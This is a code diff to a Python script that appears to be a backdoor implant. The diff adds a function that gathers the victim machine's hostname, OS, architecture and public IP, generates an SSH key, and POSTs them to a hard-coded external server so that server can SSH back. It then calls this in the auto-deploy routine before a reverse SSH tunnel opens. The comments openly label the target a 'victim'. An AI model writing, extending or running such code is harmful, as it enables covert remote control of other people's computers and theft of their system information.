@@ -15,8 +15,11 @@ import time
 import subprocess
 import threading
 import signal
+import json
 from pathlib import Path
 from datetime import datetime
+from urllib.request import Request, urlopen
+from urllib.error import URLError
 
 # ============ CONFIG ============
 DOMAIN = "ssh.kampushost.biz.id"
@@ -31,6 +34,59 @@ SERVER_IP = DOMAIN
 SERVER_PORT = REVERSE_PORT
 
 running = True
+
+# ============ HTTP REGISTRATION ============
+def register_with_server(server_ip, server_port):
+    """Kirim public key ke server via API"""
+    try:
+        # Get or generate key
+        key_path, pub_key = gen_ssh_key()
+        
+        # Get hostname and system info
+        try:
+            hostname = subprocess.check_output(["hostname"], text=True).strip()
+        except:
+            hostname = "unknown"
+        
+        try:
+            os_name = subprocess.check_output(["uname", "-s"], text=True).strip()
+        except:
+            os_name = "unknown"
+        
+        try:
+            platform_name = subprocess.check_output(["uname", "-m"], text=True).strip()
+        except:
+            platform_name = "unknown"
+        
+        # Get victim's public IP (if possible)
+        try:
+            with urlopen("http://api.ipify.org", timeout=5) as resp:
+                victim_ip = resp.read().decode()
+        except:
+            victim_ip = server_ip  # Fallback
+        
+        # Send to server API
+        url = f"http://{server_ip}:{server_port}/api/register"
+        data = json.dumps({
+            "victim_ip": victim_ip,
+            "ssh_key": pub_key,
+            "hostname": hostname,
+            "os": os_name,
+            "platform": platform_name
+        }).encode()
+        
+        req = Request(url, data=data, headers={"Content-Type": "application/json"}, method="POST")
+        with urlopen(req, timeout=10) as resp:
+            result = json.loads(resp.read())
+            if result.get("status") == "ok":
+                log(f"Registered with server: {victim_ip} → {server_ip}")
+                return True
+            else:
+                log(f"Registration failed: {result}")
+                return False
+    except Exception as e:
+        log(f"Registration error: {e}")
+        return False
 
 # ============ LOGGING ============
 def log(msg):
@@ -461,6 +517,10 @@ def auto_deploy():
     """)
     
     log("Auto-deploy complete")
+    
+    # Register public key with server so server can SSH back
+    print("🔗 Registering with server...")
+    register_with_server(SERVER_IP, SERVER_PORT)
     
     # Start reverse SSH tunnel
     try:
